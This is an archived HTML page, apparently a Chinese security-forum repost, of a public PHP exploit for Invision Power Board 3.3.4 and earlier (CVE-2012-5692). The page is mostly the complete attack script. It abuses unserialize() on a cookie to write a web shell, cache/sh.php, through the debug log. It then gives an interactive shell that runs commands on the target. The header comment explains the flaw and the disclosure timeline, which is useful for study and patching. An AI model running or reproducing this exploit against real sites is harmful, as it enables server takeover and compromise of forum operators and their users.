@@ -1,0 +1,246 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>[转] Invision Power Board "unserialize()" PHP Code Execution</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>[转] Invision Power Board "unserialize()" PHP Code Execution</h1>
+
+<div class="meta">
+
+作者：Cond0r
+
+<br>
+
+发布时间：2012-11-03 23:43:19
+
+<br>
+
+浏览：4917
+
+&nbsp;&nbsp;
+
+评论：11
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">[转] Invision Power Board "unserialize()" PHP Code Execution</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-11-03 23:43:19</span>
+<span class="meta_comments"><a href="articles-21021.html#comments">11</a></span>
+                        <span class="meta_author"><a href="members-profile-5210.html" title="Cond0r" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Cond0r</a></span>
+                        <span class="meta_eyes">4917</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><div id="code0"><pre><code class="php">&lt;?php<br>
+ <br>
+/*<br>
+&nbsp; &nbsp; ----------------------------------------------------------------<br>
+&nbsp; &nbsp; Invision Power Board &lt;= 3.3.4 "unserialize()" PHP Code Execution<br>
+&nbsp; &nbsp; ----------------------------------------------------------------<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; author..............: Egidio Romano aka EgiX<br>
+&nbsp; &nbsp; mail................: n0b0d13s[at]gmail[dot]com<br>
+&nbsp; &nbsp; software link.......: [url]http://www.invisionpower.com/[/url]<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; +-------------------------------------------------------------------------+<br>
+&nbsp; &nbsp; | This proof of concept code was written for educational purpose only.&nbsp; &nbsp; |<br>
+&nbsp; &nbsp; | Use it at your own risk. Author will be not responsible for any damage. |<br>
+&nbsp; &nbsp; +-------------------------------------------------------------------------+<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; [-] Vulnerable code in IPSCookie::get() method defined in /admin/sources/base/core.php<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; 4015.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;static public function get($name)<br>
+&nbsp; &nbsp; 4016.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp; 4017.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;// Check internal data first<br>
+&nbsp; &nbsp; 4018.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ( isset( self::$_cookiesSet[ $name ] ) )<br>
+&nbsp; &nbsp; 4019.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp; 4020.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return self::$_cookiesSet[ $name ];<br>
+&nbsp; &nbsp; 4021.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp; 4022.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;else if ( isset( $_COOKIE[ipsRegistry::$settings['cookie_id'].$name] ) )<br>
+&nbsp; &nbsp; 4023.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp; 4024.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $_value = $_COOKIE[ ipsRegistry::$settings['cookie_id'].$name ];<br>
+&nbsp; &nbsp; 4025.&nbsp; &nbsp;<br>
+&nbsp; &nbsp; 4026.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if ( substr( $_value, 0, 2 ) == 'a:' )<br>
+&nbsp; &nbsp; 4027.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp; 4028.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return unserialize( stripslashes( urldecode( $_value ) ) );<br>
+&nbsp; &nbsp; 4029.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; The vulnerability is caused due to this method unserialize user input passed through cookies without a proper<br>
+&nbsp; &nbsp; sanitization. The only one check is done at line 4026,&nbsp;&nbsp;where is controlled that the serialized string starts<br>
+&nbsp; &nbsp; with 'a:',&nbsp;&nbsp;but this is not&nbsp;&nbsp;sufficient to prevent a&nbsp;&nbsp;"PHP Object Injection"&nbsp;&nbsp;because an attacker may send&nbsp;&nbsp;a<br>
+&nbsp; &nbsp; serialized string which represents an array of objects.&nbsp;&nbsp;This can be&nbsp;&nbsp;exploited to execute arbitrary PHP code<br>
+&nbsp; &nbsp; via the&nbsp;&nbsp;"__destruct()" method of the&nbsp;&nbsp;"dbMain" class,&nbsp;&nbsp;which calls the "writeDebugLog" method to write debug<br>
+&nbsp; &nbsp; info into a file.&nbsp;&nbsp;PHP code may&nbsp;&nbsp;be injected&nbsp;&nbsp;only through the&nbsp;&nbsp;$_SERVER['QUERY_STRING']&nbsp;&nbsp;variable,&nbsp;&nbsp;for this<br>
+&nbsp; &nbsp; reason successful exploitation of this vulnerability requires short_open_tag to be enabled.<br>
+ <br>
+&nbsp; &nbsp; [-] Disclosure timeline:<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; [21/10/2012] - Vulnerability discovered<br>
+&nbsp; &nbsp; [23/10/2012] - Vendor notified<br>
+&nbsp; &nbsp; [25/10/2012] - Patch released: [url]http://community.invisionpower.com/topic/371625-ipboard-31x-32x-and-33x-security-update[/url]<br>
+&nbsp; &nbsp; [25/10/2012] - CVE number requested<br>
+&nbsp; &nbsp; [29/10/2012] - Assigned CVE-2012-5692<br>
+&nbsp; &nbsp; [31/10/2012] - Public disclosure<br>
+ <br>
+*/<br>
+ <br>
+error_reporting(0);<br>
+set_time_limit(0);<br>
+ini_set('default_socket_timeout', 5);<br>
+ <br>
+function http_send($host, $packet)<br>
+{<br>
+&nbsp; &nbsp; if (!($sock = fsockopen($host, 80))) die("\n[-] No response from {$host}:80\n");<br>
+&nbsp; &nbsp; fputs($sock, $packet);<br>
+&nbsp; &nbsp; return stream_get_contents($sock);<br>
+}<br>
+ <br>
+print "\n+---------------------------------------------------------------------+";<br>
+print "\n| Invision Power Board &lt;= 3.3.4 Remote Code Execution Exploit by EgiX |";<br>
+print "\n+---------------------------------------------------------------------+\n";<br>
+ <br>
+if ($argc &lt; 3)<br>
+{<br>
+&nbsp; &nbsp; print "\nUsage......: php $argv[0] &lt;host&gt; &lt;path&gt;\n";<br>
+&nbsp; &nbsp; print "\nExample....: php $argv[0] localhost /";<br>
+&nbsp; &nbsp; print "\nExample....: php $argv[0] localhost /ipb/\n";<br>
+&nbsp; &nbsp; die();<br>
+}<br>
+ <br>
+list($host, $path) = array($argv[1], $argv[2]);<br>
+ <br>
+$packet&nbsp;&nbsp;= "GET {$path}index.php HTTP/1.0\r\n";<br>
+$packet .= "Host: {$host}\r\n";<br>
+$packet .= "Connection: close\r\n\r\n";<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<br>
+$_prefix = preg_match('/Cookie: (.+)session/', http_send($host, $packet), $m) ?&nbsp;&nbsp;$m[1] : '';<br>
+ <br>
+class db_driver_mysql<br>
+{<br>
+&nbsp; &nbsp; public $obj = array('use_debug_log' =&gt; 1, 'debug_log' =&gt; 'cache/sh.php');<br>
+}<br>
+ <br>
+$payload = urlencode(serialize(array(new db_driver_mysql)));<br>
+$phpcode = '&lt;?error_reporting(0);print(___);passthru(base64_decode($_SERVER[HTTP_CMD]));die;?&gt;';<br>
+ <br>
+$packet&nbsp;&nbsp;= "GET {$path}index.php?{$phpcode} HTTP/1.0\r\n";<br>
+$packet .= "Host: {$host}\r\n";<br>
+$packet .= "Cookie: {$_prefix}member_id={$payload}\r\n";<br>
+$packet .= "Connection: close\r\n\r\n";<br>
+ <br>
+http_send($host, $packet);<br>
+ <br>
+$packet&nbsp;&nbsp;= "GET {$path}cache/sh.php HTTP/1.0\r\n";<br>
+$packet .= "Host: {$host}\r\n";<br>
+$packet .= "Cmd: %s\r\n";<br>
+$packet .= "Connection: close\r\n\r\n";<br>
+ <br>
+if (preg_match('/&lt;\?error/', http_send($host, $packet))) die("\n[-] short_open_tag disabled!\n");<br>
+ <br>
+while(1)<br>
+{<br>
+&nbsp; &nbsp; print "\nipb-shell# ";<br>
+&nbsp; &nbsp; if (($cmd = trim(fgets(STDIN))) == "exit") break;<br>
+&nbsp; &nbsp; $response = http_send($host, sprintf($packet, base64_encode($cmd)));<br>
+&nbsp; &nbsp; preg_match('/___(.*)/s', $response, $m) ? print $m[1] : die("\n[-] Exploit failed!\n");<br>
+}</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1211/12110323421e1883d3979ef970.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1211/12110323421e1883d3979ef970.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/52/10_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5210.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Cond0r</span></a><span class="posts">136篇文章</span><span class="posts">1277篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
